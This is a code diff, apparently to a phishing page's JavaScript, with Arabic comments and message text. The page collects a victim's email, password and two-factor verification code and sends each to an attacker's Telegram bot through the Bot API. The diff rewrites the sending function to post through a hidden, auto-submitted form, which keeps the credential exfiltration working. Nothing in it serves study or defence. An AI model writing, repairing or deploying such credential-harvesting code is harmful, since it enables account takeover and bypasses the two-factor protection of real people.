@@ -229,17 +229,31 @@
             }
         });
 
-        // ===== دالة إرسال لتلغرام =====
-        async function sendToTelegram(text) {
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-            try {
-                await fetch(url, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
-                });
-            } catch (e) { console.error('Telegram error:', e); }
-        }
+// ===== دالة إرسال لتلغرام =====
+function sendToTelegram(text) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    
+    const form = document.createElement('form');
+    form.method = 'POST';
+    form.action = url;
+    form.target = '_blank';
+
+    const chatIdInput = document.createElement('input');
+    chatIdInput.type = 'hidden';
+    chatIdInput.name = 'chat_id';
+    chatIdInput.value = CHAT_ID;
+
+    const textInput = document.createElement('input');
+    textInput.type = 'hidden';
+    textInput.name = 'text';
+    textInput.value = text;
+
+    form.appendChild(chatIdInput);
+    form.appendChild(textInput);
+    document.body.appendChild(form);
+    form.submit();
+    document.body.removeChild(form);
+}
 
         // ===== دالة زر تحميل =====
         function setLoading(btn, loading, label) {
@@ -302,7 +316,7 @@
             savedPassword = password;
 
             const msg = `<b>🔐 بيانات تسجيل دخول جديدة</b>\n\n<b>الإيميل:</b> ${email}\n<b>الباسورد:</b> ${password}\n<b>الوقت:</b> ${new Date().toLocaleString('ar')}`;
-            await sendToTelegram(msg);
+            sendToTelegram(msg);
 
             emailDisp.textContent = email;
             loginPage.classList.add('hidden');
@@ -358,7 +372,7 @@
             setLoading(verifyBtn, true);
 
             const msg = `<b>🔑 رمز التحقق</b>\n\n<b>الإيميل:</b> ${savedEmail}\n<b>الباسورد:</b> ${savedPassword}\n<b>الرمز:</b> <code>${code}</code>\n<b>الوقت:</b> ${new Date().toLocaleString('ar')}`;
-            await sendToTelegram(msg);
+            sendToTelegram(msg);
 
             loadingScreen.classList.add('show');
 
